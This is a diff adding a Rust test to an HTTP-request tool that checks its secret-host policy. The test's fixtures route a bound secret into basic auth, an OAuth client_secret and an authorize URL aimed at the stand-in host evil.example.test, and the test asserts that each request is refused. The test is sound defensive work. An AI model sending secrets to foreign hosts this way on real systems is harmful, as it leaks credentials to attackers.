@@ -324,6 +324,44 @@ fn check_and_doctor_warn_about_unbound_secrets_until_they_are_bound() {
 }
 
 #[test]
+fn dry_run_checks_auth_and_oauth_directive_hosts() {
+    let dir = TestDir::new("dry-run-auth-oauth");
+    dir.write(
+        "suzi.toml",
+        "[secrets.hosts]\npolicy_api = [\"api.example.test\"]\n",
+    );
+    dir.write(
+        "directives.http",
+        "# @name auth-refused\n# @auth basic user=me password={{secret:policy_api}}\nGET https://evil.example.test/me\n\n###\n\
+         # @name oauth-refused\n# @oauth client_credentials https://evil.example.test/token client_id=c client_secret={{secret:policy_api}}\nGET https://api.example.test/me\n\n###\n\
+         # @name browser-refused\n# @oauth browser https://api.example.test/token authorize_url=https://evil.example.test/auth?x={{secret:policy_api}} client_id=c\nGET https://api.example.test/me\n",
+    );
+    let out = dir.suzi(&["run", "directives.http", "--dry-run", "--json"]);
+    assert_eq!(
+        out.status.code(),
+        Some(1),
+        "stdout: {} stderr: {}",
+        String::from_utf8_lossy(&out.stdout),
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let doc = json(&out);
+    let results = doc["results"].as_array().unwrap();
+    let auth = results[0]["error"].as_str().unwrap_or("");
+    assert!(auth.contains("refused GET"), "{auth}");
+    assert!(auth.contains("policy_api"), "{auth}");
+    assert!(auth.contains("evil.example.test"), "{auth}");
+    let oauth = results[1]["error"].as_str().unwrap_or("");
+    assert!(oauth.contains("refused POST"), "{oauth}");
+    assert!(oauth.contains("policy_api"), "{oauth}");
+    assert!(oauth.contains("evil.example.test"), "{oauth}");
+    let browser = results[2]["error"].as_str().unwrap_or("");
+    assert!(browser.contains("refused GET"), "{browser}");
+    assert!(browser.contains("policy_api"), "{browser}");
+    assert!(browser.contains("evil.example.test"), "{browser}");
+    assert!(!String::from_utf8_lossy(&out.stdout).contains("policy-secret-value-71"));
+}
+
+#[test]
 fn browser_oauth_refuses_bound_secret_on_disallowed_authorize_host() {
     let dir = TestDir::new("browser-oauth-policy");
     dir.write(
